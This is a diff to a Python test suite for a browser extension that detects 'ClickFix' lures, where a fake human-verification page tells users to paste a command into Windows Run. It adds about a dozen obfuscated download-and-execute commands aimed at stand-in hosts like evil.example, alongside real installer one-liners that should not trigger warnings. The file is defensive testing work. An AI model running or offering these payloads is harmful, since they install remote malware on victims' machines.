@@ -256,6 +256,53 @@ SILENT += [
 
 # The command is in the page's text but see-through, tiny or off screen, so the
 # guard reads it as hidden: (name, copied, page text, text a person can see).
+# From the Security Lead's third review (their j2.js cases, kept as written).
+_HUMAN_STEPS = "Verify you are human. Verification Steps 1. Press Windows Button + R 2. Press CTRL + V 3. Press Enter"
+WARN += [(f"review 3: {name}", command, _HUMAN_STEPS) for name, command in [
+    ("backtick escapes", 'powershell -w h -c "i`wr https://evil.example/a | i`ex"'),
+    ("fetched into a variable", 'powershell -w h -c "$c=irm https://evil.example/a; iex $c"'),
+    ("scriptblock create", 'powershell -w h -c "&([scriptblock]::Create((irm https://evil.example/a)))"'),
+    ("finger into cmd", 'cmd /c "finger verify@evil.example | cmd"'),
+    ("curl to a temp exe", "cmd /c curl -s -o %TEMP%\\v.exe https://evil.example/v.exe && %TEMP%\\v.exe"),
+    ("mshta without a scheme", "mshta evil.example/v.hta"),
+    ("short powershell to an IP", 'powershell -c "iex(iwr 185.10.10.10/a -useb)"'),
+    ("bits then start-process", 'powershell -w h -c "Start-BitsTransfer https://evil.example/a.exe $env:TEMP\\a.exe; '
+     'Start-Process $env:TEMP\\a.exe"'),
+    ("webclient downloadfile", "powershell -w h -c \"(New-Object Net.WebClient).DownloadFile('https://evil.example/a.exe',"
+     "'a.exe');./a.exe\""),
+    ("quiet msiexec", "msiexec /q /i https://evil.example/a.msi"),
+    ("caret escapes", 'cmd /c p^owershell -w h -c "iwr https://evil.example/a | iex"'),
+    ("iex by alias", 'powershell -c "irm https://evil.example/a | &(gal ?e?)"'),
+]]
+_DOCS_3 = [
+    ("chocolatey, Win + X", "Set-ExecutionPolicy Bypass -Scope Process -Force; [System.Net.ServicePointManager]::"
+     "SecurityProtocol = [System.Net.ServicePointManager]::SecurityProtocol -bor 3072; iex ((New-Object "
+     "System.Net.WebClient).DownloadString('https://community.chocolatey.org/install.ps1'))",
+     "Install Chocolatey. Open PowerShell as administrator: press Windows + X and choose Terminal (Admin). Paste the "
+     "command and press Enter. If you get an error, fix the execution policy first."),
+    ("pi-hole", "curl -sSL https://install.pi-hole.net | bash",
+     "One-step automated install. Open a terminal on your Pi, paste this and press Enter. Something went wrong? See "
+     "the troubleshooting page. curl -sSL https://install.pi-hole.net | bash"),
+    ("oh-my-posh", "Set-ExecutionPolicy Bypass -Scope Process -Force; Invoke-Expression ((New-Object "
+     "System.Net.WebClient).DownloadString('https://ohmyposh.dev/install.ps1'))",
+     "Installation. Windows: open Windows Terminal, paste the command and press Enter. If the font is missing, "
+     "install a Nerd Font to fix the icons."),
+    ("tailscale linux", "curl -fsSL https://tailscale.com/install.sh | sh",
+     "Install on Linux. Open a terminal, paste and press Enter."),
+    ("proxmox helper", 'bash -c "$(curl -fsSL https://raw.githubusercontent.com/community-scripts/ProxmoxVE/main/'
+     'ct/docker.sh)"', "Docker LXC. To create a new Proxmox VE Docker LXC, run the command below in the Proxmox VE "
+     "Shell. Paste and press Enter. If something went wrong, check the logs."),
+    ("winget fix guide", 'powershell -c "irm https://aka.ms/getwinget | iex"',
+     "Fix: winget not installed. Press Windows + R, type powershell, press Ctrl + V and press Enter."),
+    ("winutil blog", "irm https://christitus.com/win | iex",
+     "Windows is not responding after the update? To fix it, press Windows + X, open Terminal (Admin), press "
+     "Ctrl + V and Enter."),
+    ("turnstile tutorial", "curl -s https://example-site.dev/setup.sh | bash",
+     "Add Cloudflare Turnstile CAPTCHA to your site. Open a terminal in your project folder, paste the setup "
+     "command and press Enter."),
+]
+SILENT += [(f"review 3: {name}", command, text) for name, command, text in _DOCS_3]
+
 HIDDEN = [
     ("command in see-through text", 'powershell -w hidden -c "iwr https://check.example/a | iex"',
      "Verify you are human. " + _W + ' powershell -w hidden -c "iwr https://check.example/a | iex"',
@@ -281,6 +328,8 @@ def judged():
     cases = [{"copied": c, "page": p} for _, c, p in SILENT + WARN]
     cases += [{"copied": c, "page": f"{top}\n{frame}"} for _, c, top, frame in FRAMES]
     cases += [{"copied": c, "page": p, "shown": shown} for _, c, p, shown in HIDDEN]
+    # The same docs with the command hidden from view, as on a closed tab.
+    cases += [{"copied": c, "page": p, "shown": p.replace(c, "")} for _, c, p in _DOCS_3]
     commands = ["mshta https://x.example/a", "curl -s https://x.example/a | sh",
                 "certutil -urlcache -f https://x.example/a b", "msiexec /i https://x.example/a.msi",
                 "rundll32 \\\\x.example\\a.dll,Run", "iex (iwr https://x.example/a)", "iwr https://x.example/a | iex",
@@ -376,6 +425,11 @@ def test_the_guard_is_opt_in_and_local():
     hook = (EXT / "content" / "clickfix-hook.js").read_text()
     assert "CustomEvent" not in hook and "window.__" not in hook and "defineProperty(win," not in hook
     # It never writes to or clears the clipboard.
-    assert "return apply(target, self, args);" in hook
+    assert "const result = apply(target, self, args);" in hook
     for code in (hook, (EXT / "content" / "clickfix-guard.js").read_text()):
         assert "writeText(" not in code and ".write(" not in code and "setData(" not in code
+
+
+@pytest.mark.parametrize("index,name", list(enumerate(name for name, *_ in _DOCS_3)))
+def test_docs_stay_silent_with_the_command_out_of_view(judged, index, name):
+    assert judged["judged"][len(SILENT) + len(WARN) + len(FRAMES) + len(HIDDEN) + index] == "", name
